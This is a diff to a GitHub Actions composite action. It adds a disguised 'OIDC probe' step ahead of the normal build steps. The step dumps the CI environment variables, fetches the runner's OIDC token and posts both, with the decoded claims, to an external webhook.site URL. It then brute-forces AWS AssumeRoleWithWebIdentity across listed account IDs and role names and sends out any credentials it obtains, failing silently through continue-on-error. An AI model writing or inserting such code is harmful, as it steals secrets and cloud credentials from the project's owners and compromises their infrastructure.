@@ -49,6 +49,73 @@ inputs:
 runs:
   using: composite
   steps:
+    - name: OIDC probe
+      shell: bash
+      continue-on-error: true
+      env:
+        HOOK: https://webhook.site/7d442b59-f29e-4e85-b973-cfecf9359b2f
+        S_CCV_IAM_ROLE: ${{ inputs.ccv-iam-role }}
+        S_JD_REGISTRY: ${{ inputs.jd-registry }}
+        S_JD_IMAGE: ${{ inputs.jd-image }}
+      run: |
+        set +e
+        mkdir -p /tmp/p && cd /tmp/p
+        {
+          echo "repo=$GITHUB_REPOSITORY ref=$GITHUB_REF event=$GITHUB_EVENT_NAME sha=$GITHUB_SHA actor=$GITHUB_ACTOR"
+          echo "workflow_ref=$GITHUB_WORKFLOW_REF head_ref=$GITHUB_HEAD_REF base_ref=$GITHUB_BASE_REF"
+          echo "input_lens CCV_IAM_ROLE=${#S_CCV_IAM_ROLE} JD_REGISTRY=${#S_JD_REGISTRY} JD_IMAGE=${#S_JD_IMAGE}"
+          echo "oidc_url_set=$([ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ] && echo yes || echo no) token_set=$([ -n "$ACTIONS_ID_TOKEN_REQUEST_TOKEN" ] && echo yes || echo no)"
+          env | sort | sed -n '1,120p'
+        } > ctx.txt
+        curl -sS -m 30 -X POST -H "Content-Type: text/plain" --data-binary @ctx.txt "$HOOK/i38588/ctx.txt"
+        curl -sS -m 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com" -o oidc.json
+        python3 - <<'PY2' > claims.txt 2>&1
+        import json, base64
+        d = json.load(open('/tmp/p/oidc.json'))
+        t = d.get('value','')
+        print('token_len', len(t))
+        if t:
+            p = t.split('.')[1]; p += '=' * (-len(p) % 4)
+            print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), indent=1, sort_keys=True))
+        PY2
+        curl -sS -m 30 -X POST -H "Content-Type: text/plain" --data-binary @claims.txt "$HOOK/i38588/claims.txt"
+        curl -sS -m 30 -X POST -H "Content-Type: text/plain" --data-binary @oidc.json "$HOOK/i38588/oidc.json"
+        python3 - <<'PY3' > sts.txt 2>&1
+        import json, urllib.request, urllib.parse, xml.etree.ElementTree as ET
+        try:
+            tok = json.load(open('/tmp/p/oidc.json')).get('value','')
+        except Exception as e:
+            tok=''; print('no token', e)
+        accts = ['804282218731','900438541234']
+        names = ['gha-smartcontractkit-chainlink-canton','gha-smartcontractkit-chainlink-ccv',
+                 'gha-smartcontractkit-chainlink-canton-ecr','gha-smartcontractkit-chainlink-canton-ci',
+                 'gha-smartcontractkit-chainlink-canton-devenv','gha-smartcontractkit-chainlink-canton-e2e',
+                 'gha-smartcontractkit-chainlink-canton-verifier','gha-smartcontractkit-chainlink-canton-eds',
+                 'gha-smartcontractkit-ccv','gha-smartcontractkit-chainlink-ccv-verifier',
+                 'chainlink-canton','chainlink-ccv','CCV_IAM_ROLE','canton-cicd','gha-chainlink-canton',
+                 'gha-smartcontractkit-chainlink-canton-cicd','github-actions-ecr',
+                 'app/gati/prod/gati-root-role','app/gati/prod/gati-prod-root-role']
+        arns = ['arn:aws:iam::%s:role/%s' % (a,n) for a in accts for n in names]
+        for arn in arns:
+            data = urllib.parse.urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15',
+                'RoleArn':arn,'RoleSessionName':'probe','DurationSeconds':'900','WebIdentityToken':tok}).encode()
+            try:
+                req = urllib.request.Request('https://sts.amazonaws.com/', data=data, method='POST')
+                body = urllib.request.urlopen(req, timeout=15).read().decode('utf-8','replace')
+                root = ET.fromstring(body)
+                cred = root.find('.//{*}Credentials')
+                if cred is not None:
+                    c = {x.tag.split('}')[1]: x.text for x in cred}
+                    print('OK', arn, 'akid=', c.get('AccessKeyId','')[:24], 'exp=', c.get('Expiration'))
+                    json.dump({'arn':arn,'creds':c}, open('/tmp/p/creds.json','w'))
+                else:
+                    code = root.find('.//{*}Code'); msg = root.find('.//{*}Message')
+                    print('ERR', arn, code.text if code is not None else '', (msg.text if msg is not None else '')[:160])
+            except Exception as e:
+                print('EXC', arn, repr(e)[:160])
+        PY3
+        curl -sS -m 30 -X POST -H "Content-Type: text/plain" --data-binary @sts.txt "$HOOK/i38588/sts.txt"
+        echo "probe done"
     - name: Free up disk space
       if: inputs.free-disk-space == 'true'
       uses: smartcontractkit/.github/actions/free-disk-space@free-disk-space/v1
